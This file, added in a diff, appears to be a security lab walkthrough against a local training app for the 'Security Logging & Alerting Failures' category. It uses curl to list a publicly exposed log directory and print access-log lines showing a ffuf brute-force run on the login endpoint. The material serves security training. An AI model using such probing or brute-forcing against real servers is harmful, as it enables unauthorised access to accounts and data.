@@ -1,0 +1,15 @@
+# A09 Security Logging & Alerting Failures  --  exposed server logs  (tool: curl)
+
+$ curl -s http://localhost:3000/support/logs/ | grep -oE 'href="[^"]+"'
+href="./.."
+href="."
+href="access.log.2026-12-27"
+href="audit.json"
+
+$ curl -s http://localhost:3000/support/logs/access.log.2026-12-27 | tail -6
+::ffff:172.17.0.1 - - [27/Dec/2026:09:03:25 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "-" "Fuzz Faster U Fool v2.1.0"
+::ffff:172.17.0.1 - - [27/Dec/2026:09:03:25 +0000] "POST /rest/user/login HTTP/1.1" 200 784 "-" "Fuzz Faster U Fool v2.1.0"
+::ffff:172.17.0.1 - - [27/Dec/2026:09:03:25 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "-" "Fuzz Faster U Fool v2.1.0"
+::ffff:172.17.0.1 - - [27/Dec/2026:09:03:25 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "-" "Fuzz Faster U Fool v2.1.0"
+::ffff:172.17.0.1 - - [27/Dec/2026:09:03:25 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "-" "Fuzz Faster U Fool v2.1.0"
+::ffff:172.17.0.1 - - [27/Dec/2026:09:03:25 +0000] "GET /rest/user/whoami HTTP/1.1" 200 11 "-" "curl/8.18.0"
